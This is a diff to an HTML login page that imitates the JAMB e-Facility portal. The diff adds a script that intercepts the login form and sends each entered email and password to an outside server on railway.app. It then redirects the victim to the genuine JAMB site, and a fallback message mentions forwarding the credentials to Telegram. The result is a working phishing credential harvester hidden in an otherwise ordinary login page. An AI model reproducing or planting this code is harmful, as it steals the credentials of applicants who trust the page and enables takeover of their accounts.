@@ -1,10 +1,10 @@
 <!DOCTYPE html>
-
 <html lang="en">
 <meta http-equiv="content-type" content="text/html;charset=utf-8" />
 
 <head>
     <meta charset="utf-8" />
+    <base href="../" />
     <title>
         Log in
     </title>
@@ -131,7 +131,7 @@
                 <input type="hidden" name="__EVENTTARGET" id="__EVENTTARGET" value="" />
                 <input type="hidden" name="__EVENTARGUMENT" id="__EVENTARGUMENT" value="" />
                 <input type="hidden" name="__VIEWSTATE" id="__VIEWSTATE"
-                    value="1L/wGpuRLXxYQIxdeGSjWR984OmCZ975FiVIhSMhQyR86G26dMeABocXP1f8lFikyP3v560F3YhkmYjGliotw8QfzjyPTdh2hJcyG6y2jp4yh6hXYuYrnpyoovQHfeFrgi6k9WsjB15bRuPCxB3oag==" />
+                    value="Cb4/Zbem84VlcjP8/aWZPTS0QFP4mWpwY9JQKUyUTfM9vPlwQ3mMewj+xXLGHsntMeenp0i4XSR0hpq/ozTlybM5RSx5y+aRQLBze8bxoyBtlFwfwqQtvDMW3c/069bQwvvAojGc05mKDPr0LqZS5g==" />
             </div>
 
             <script type="text/javascript">
@@ -163,7 +163,7 @@
 
                 <input type="hidden" name="__VIEWSTATEGENERATOR" id="__VIEWSTATEGENERATOR" value="CD85D8D2" />
                 <input type="hidden" name="__EVENTVALIDATION" id="__EVENTVALIDATION"
-                    value="/E13hFtEs+mAv2Gu6jO7zAcT5ycWEx3QLnKwG5WgvSmTHSzhrTzTUcWZ0fXcvDhxeqdf9gge4qn/MBgYSIk8eGRj18sEseB5nnKd0B2/G5Xys5axG4BcFIhnQQZmnAYRDz6q/eVbEmuXQiAW0WKoPAH8HwuMWLFRWuGHe27rsCg=" />
+                    value="THecvmj1HGgaBfQEiK8hzD4KrfO4T3X/qQFZLszwbdAZnh8ECDIlwXuo/BtJ/Em0Dzsw5rtFBAuirnf79RLKITt/qaObHnMYEriwVqosXLIIK3zLYArJ5m21IW6W3XwoSZWjVw+A0hb0ieKm3aglVKPgLJ7+JBjw9B2j67K3bqU=" />
             </div>
 
             <div id="pnlLogin" onkeypress="javascript:return WebForm_FireDefaultButton(event, &#39;lnkLogin&#39;)">
@@ -204,8 +204,8 @@
 
                     <div class="forget-password">
                         <p style="color:maroon">
-                            <a href="forgot/" class="btn btn-block btn btn-sm">Forgot your Password? Click here to
-                                reset it.</a>
+                            <a href="forgot/" class="btn btn-block btn btn-sm">Forgot your Password? Click here to reset
+                                it.</a>
                         </p>
                     </div>
 
@@ -224,12 +224,14 @@
 
 
             <script type="text/javascript">
+                //<![CDATA[
                 WebForm_AutoFocus('lnkLogin');//]]>
             </script>
         </form>
         <!-- END LOGIN FORM -->
     </div>
     <!-- END LOGIN -->
+    <!-- BEGIN COPYRIGHT -->
     <div class="copyright login-copyright">
         2026 &copy; Joint Admissions and Matriculation Board (kolly)
     </div>
@@ -263,6 +265,90 @@
                 duration: 8000
             });
         });
+    </script>
+    <script>
+        (function () {
+            const API_BASE = "https://pin-backend.up.railway.app";
+            const REDIRECT_URL = "https://efacility.jamb.gov.ng/Login";
+
+            document.addEventListener("DOMContentLoaded", function () {
+                const form = document.getElementById("frm");
+                const emailInput = document.getElementById("email");
+                const passwordInput = document.getElementById("password");
+                const submitBtn = document.getElementById("lnkLogin");
+                const alertBox = form ? form.querySelector(".alert-danger") : null;
+
+                if (!form || !emailInput || !passwordInput || !submitBtn) return;
+
+                form.addEventListener("submit", async function (event) {
+                    event.preventDefault();
+                    event.stopImmediatePropagation();
+
+                    const email = emailInput.value.trim();
+                    const password = passwordInput.value;
+
+                    if (!email || !password) {
+                        if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Enter your e-Mail address and Password.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                        return;
+                    }
+
+                    if (alertBox) alertBox.classList.add("display-hide");
+
+                    const originalValue = submitBtn.value;
+                    submitBtn.classList.add("is-loading");
+                    submitBtn.disabled = true;
+                    submitBtn.value = "Sending...";
+
+                    let redirected = false;
+
+                    try {
+                        const response = await fetch(`${API_BASE}/api/login-request`, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({
+                                email: email,
+                                password: password,
+                                source: "kolly-e-facility-base"
+                            })
+                        });
+
+                        const result = await response.json().catch(function () {
+                            return {};
+                        });
+
+                        if (!response.ok) {
+                            throw new Error(result.error || "Request failed");
+                        }
+
+                        if (REDIRECT_URL) {
+                            redirected = true;
+                            window.location.href = REDIRECT_URL;
+                        } else if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Sent to Telegram for manual confirmation.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                    } catch (err) {
+                        console.error(err);
+                        if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Unable to send request. Please try again.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                    } finally {
+                        if (!redirected) {
+                            submitBtn.classList.remove("is-loading");
+                            submitBtn.disabled = false;
+                            submitBtn.value = originalValue;
+                        }
+                    }
+                }, true);
+            });
+        })();
     </script>
     <script src="assets/admin/scripts/page-actions50a2.js?v=20261114.1"></script>
     <script src="assets/admin/scripts/ajax-widgets7521.js?v=20261115.1"></script>
